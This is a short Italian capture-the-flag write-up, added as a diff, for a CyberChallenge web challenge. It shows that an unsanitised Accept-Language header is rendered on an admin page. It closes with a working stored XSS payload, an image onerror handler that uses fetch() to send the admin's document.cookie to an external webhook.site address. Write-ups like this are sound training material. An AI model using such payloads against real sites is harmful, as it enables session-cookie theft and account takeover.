@@ -1,0 +1,24 @@
+La pagina si presenta con una form che permette di "contattare" qualcuno.
+I campi della form includono:
+- Nome
+- Indirizzo email
+- Messaggio
+- Proof of work (calcolare un hashcash)
+
+Leggendo index.php vediamo che tutto il nostro input viene sanificato prima di essere inserito nel db e quindi non è possibile fare una injection da li. A seguito di ciò si nota che l'unico parametro che il parametro "language" che viene preso direttamente dall'header "Accept-Language" della richiesta e cambiato dinamicamente alla scelta della lingua.
+
+Il nostro messaggio successivamente viene forgiato e mandato all'admin contemporaneamente settando il cookie flag tramite l'header set-cookie. L'admin aprirà quindi la pagina "http://super-php-i18n.challs.cyberchallenge.it/admin?id=ID_della_nostra_entry".
+
+Guardando la pagina dell'admin (admin.php) vediamo che viene stampato a schermo il nostro messaggio, mostrando:
+- Nome
+- Indirizzo email
+- Messaggio
+- Lingua (per indicare in che lingua è stato settata la pagina di chi ha mandato il messaggio)
+
+Allora noi a questo punto, tramite Burp Suite possiamo intercettare la richiesta post che viene effettuata all'invio del messaggio e provare una XSS cambiando l'header "Accept-Language" che verrà mostrato all'admin.
+
+Cambiandolo in :
+
+<IMG SRC=stocazzo onerror="fetch('https://webhook.site/9d6b3b85-c256-486f-a46d-edd0e5348ee7/'+document.cookie)"></img>
+
+Verrà triggerata una ricerca dell'immagine che fallirà e quindi all'errore verrà eseguito il JS che farà pingback ad una propria webhook con il cookie allegato, che come sappiamo il cookie è proprio la flag.
